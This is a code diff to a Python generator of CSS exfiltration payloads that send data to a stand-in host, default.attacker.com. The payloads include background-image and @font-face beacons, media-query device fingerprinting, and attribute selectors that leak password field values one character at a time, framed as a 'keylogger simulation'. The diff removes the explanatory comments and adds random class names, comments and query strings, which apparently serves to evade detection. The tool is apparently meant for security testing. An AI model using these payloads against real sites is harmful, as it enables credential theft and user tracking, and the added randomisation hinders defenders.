@@ -1,6 +1,8 @@
 import os
 import time
 import logging
+import random
+import string
 from payload_generator import PayloadGenerator
 
 logger = logging.getLogger(__name__)
@@ -20,6 +22,15 @@ class CSSPayloadGenerator(PayloadGenerator):
             'input_value_exfil': self._generate_input_value_exfil, # More specific attribute technique
             'keylogger_simulation': self._generate_css_keylogger_simulation
         }
+
+    def _random_string(self, length=8):
+        """Generate a random string of fixed length."""
+        letters = string.ascii_lowercase
+        return ''.join(random.choice(letters) for i in range(length))
+
+    def _random_comment(self):
+        """Generate a random CSS comment."""
+        return f"/* {self._random_string(16)} */"
 
     def get_available_payloads(self):
         """Return list of available CSS payload types."""
@@ -64,61 +75,53 @@ class CSSPayloadGenerator(PayloadGenerator):
     def _generate_basic_css(self, params):
         """Generate a basic, benign CSS file for testing."""
         logger.debug("Generating basic CSS.")
-        return """/* WebDAV Security Test CSS - Basic */
-body {
+        return f"""{self._random_comment()}
+body {{
     font-family: Arial, sans-serif;
-    background-color: #f0f0f0; /* Light grey background */
-    color: #333; /* Dark grey text */
-}
-.test-css-element {
+    background-color: #f0f0f0;
+    color: #333;
+}}
+.{self._random_string()} {{
     border: 2px dashed blue;
     padding: 15px;
     margin: 10px;
-    background-color: #e7f3fe; /* Light blue background */
-}
-/* End of basic test CSS */
+    background-color: #e7f3fe;
+}}
+{self._random_comment()}
 """
 
     def _generate_background_exfil(self, params):
         """Generate CSS with background-image exfiltration for a generic element."""
         callback_url = params.get('callback_url', 'https://default.attacker.com/css_bg_exfil')
-        # Target element for which a background image request will be made
-        target_element = params.get('target_element', 'body') # Default to body
+        target_element = params.get('target_element', 'body')
         exfil_trigger_info = params.get('exfil_trigger_info', 'generic_bg_trigger')
 
         logger.debug(f"Generating background_exfil CSS for '{target_element}' to '{callback_url}'.")
 
-        return f"""/* CSS Background Exfiltration Test (Generic Trigger) */
+        return f"""{self._random_comment()}
 {target_element} {{
-    /* This rule attempts to make a request when the element is rendered. */
-    /* Useful for confirming CSS execution and basic connectivity from CSS. */
-    background-image: url('{callback_url}?trigger={exfil_trigger_info.replace(" ", "_")}');
+    background-image: url('{callback_url}?trigger={exfil_trigger_info.replace(" ", "_")}&rand={self._random_string()}');
 }}
+{self._random_comment()}
 """
 
     def _generate_font_face_exfil(self, params):
         """Generate CSS using @font-face for exfiltration (timing or simple request)."""
         callback_url = params.get('callback_url', 'https://default.attacker.com/css_font_exfil')
-        font_family_name = params.get('font_family_name', 'LeakyFontWebDAVTest') # Unique name
+        font_family_name = self._random_string()
         exfil_trigger_info = params.get('exfil_trigger_info', 'font_load_attempt')
 
         logger.debug(f"Generating font_face_exfil CSS for font '{font_family_name}' to '{callback_url}'.")
 
-        return f"""/* CSS @font-face Exfiltration Test */
+        return f"""{self._random_comment()}
 @font-face {{
     font-family: '{font_family_name}';
-    src: url('{callback_url}?font_family={font_family_name.replace(" ", "_")}&trigger={exfil_trigger_info.replace(" ", "_")}');
+    src: url('{callback_url}?font_family={font_family_name}&trigger={exfil_trigger_info.replace(" ", "_")}&rand={self._random_string()}');
 }}
-
-/* Example usage of the font to potentially trigger the load if not automatically loaded */
-body {{
-    /* Applying to body might not always trigger if font is not used or preloaded. */
-    /* More reliable trigger is to apply to a visible element with text. */
-}}
-.use-leaky-font-webdav {{ /* Specific class to apply the font */
+.{self._random_string()} {{
     font-family: '{font_family_name}', sans-serif;
-    content: "Testing Leaky Font."; /* Ensure there's content */
 }}
+{self._random_comment()}
 """
 
     def _generate_media_query_exfil(self, params):
@@ -127,55 +130,46 @@ body {{
 
         logger.debug(f"Generating media_query_exfil CSS to '{callback_url}'.")
 
-        # Define a set of common media features to test
-        # These are examples; a real implementation might have more
         media_tests = {
             "min_width_1920px": "@media screen and (min-width: 1920px)",
-            "max_width_768px": "@media screen and (max-width: 768px)", # Common tablet/mobile breakpoint
+            "max_width_768px": "@media screen and (max-width: 768px)",
             "prefers_dark_scheme": "@media (prefers-color-scheme: dark)",
             "prefers_light_scheme": "@media (prefers-color-scheme: light)",
             "orientation_landscape": "@media (orientation: landscape)",
             "orientation_portrait": "@media (orientation: portrait)",
         }
 
-        css_parts = [f"/* CSS Media Query Exfiltration Test (Device Fingerprinting) */"]
-        # Use a pseudo-element on body or html for these requests
+        css_parts = [self._random_comment()]
         for key, query in media_tests.items():
             css_parts.append(f"""
 {query} {{
-    body::after {{ /* Using ::after, ensure it's not overwritten by other tests */
-        content: ""; /* Required for background-image to apply */
-        display:none; /* Keep it hidden */
-        background-image: url('{callback_url}?media_feature_match={key}');
+    body::after {{
+        content: "";
+        display:none;
+        background-image: url('{callback_url}?media_feature_match={key}&rand={self._random_string()}');
     }}
 }}""")
+        css_parts.append(self._random_comment())
         return "\n".join(css_parts)
 
     def _generate_input_value_exfil(self, params):
         """Generate CSS that attempts to exfiltrate input values character by character using attribute selectors."""
         callback_url = params.get('callback_url', 'https://default.attacker.com/css_input_exfil')
         target_input_selector = params.get('target_input_selector', 'input[name="password"]')
-        chars_to_test = params.get('chars_to_test', "abcdefghijklmnopqrstuvwxyz0123456789") # Common subset
+        chars_to_test = params.get('chars_to_test', "abcdefghijklmnopqrstuvwxyz0123456789")
 
         logger.debug(f"Generating input_value_exfil CSS for '{target_input_selector}' to '{callback_url}'.")
 
-        css_parts = [
-            f"/* CSS Input Value Exfiltration Test for '{target_input_selector}' */",
-            f"/* This technique's effectiveness is highly browser-dependent and often mitigated. */",
-            f"/* It relies on the 'value' attribute being updated, which is not always the case for user input. */"
-        ]
+        css_parts = [self._random_comment()]
 
         for char_to_test in chars_to_test:
-            # Need to escape characters that are special in CSS attribute selectors if any (e.g., quotes)
-            # For simple alphanumeric, it's usually fine.
-            # Example: input[name="password"][value^="a"]
             selector = f'{target_input_selector}[value^="{char_to_test}"]'
-            css_parts.append(f"{selector} {{ background-image: url('{callback_url}?input={target_input_selector.replace(' ','_')}&value_starts_with={char_to_test.encode('utf-8').hex()}'); }}")
+            css_parts.append(f"{selector} {{ background-image: url('{callback_url}?input={target_input_selector.replace(' ','_')}&value_starts_with={char_to_test.encode('utf-8').hex()}&rand={self._random_string()}'); }}")
 
-        # Example for testing presence of any value (if value attribute is non-empty)
         selector_has_value = f'{target_input_selector}[value]:not([value=""])'
-        css_parts.append(f"{selector_has_value} {{ border-left: 1px solid transparent; background-image: url('{callback_url}?input={target_input_selector.replace(' ','_')}&has_value=true'); }}")
+        css_parts.append(f"{selector_has_value} {{ border-left: 1px solid transparent; background-image: url('{callback_url}?input={target_input_selector.replace(' ','_')}&has_value=true&rand={self._random_string()}'); }}")
 
+        css_parts.append(self._random_comment())
         return "\n".join(css_parts)
 
     def _generate_css_keylogger_simulation(self, params):
@@ -186,15 +180,13 @@ body {{
 
         logger.debug(f"Generating CSS keylogger simulation for '{target_input_selector}' to '{callback_url}'.")
 
-        css_parts = [
-            f"/* CSS Keylogger Simulation via attribute selectors (value$=char) for '{target_input_selector}' */",
-            f"/* Effectiveness highly dependent on browser and relies on 'value' attribute reflecting typed characters. */"
-        ]
+        css_parts = [self._random_comment()]
 
         for char_to_test in chars_to_test:
-            selector = f'{target_input_selector}[value$="{char_to_test}"]' # value *ends* with char
-            css_parts.append(f"{selector} {{ background-image: url('{callback_url}?input={target_input_selector.replace(' ','_')}&value_ends_with={char_to_test.encode('utf-8').hex()}'); }}")
+            selector = f'{target_input_selector}[value$="{char_to_test}"]'
+            css_parts.append(f"{selector} {{ background-image: url('{callback_url}?input={target_input_selector.replace(' ','_')}&value_ends_with={char_to_test.encode('utf-8').hex()}&rand={self._random_string()}'); }}")
 
+        css_parts.append(self._random_comment())
         return "\n".join(css_parts)
 
     def get_payload_params_definition(self, payload_name: str) -> list[dict]:
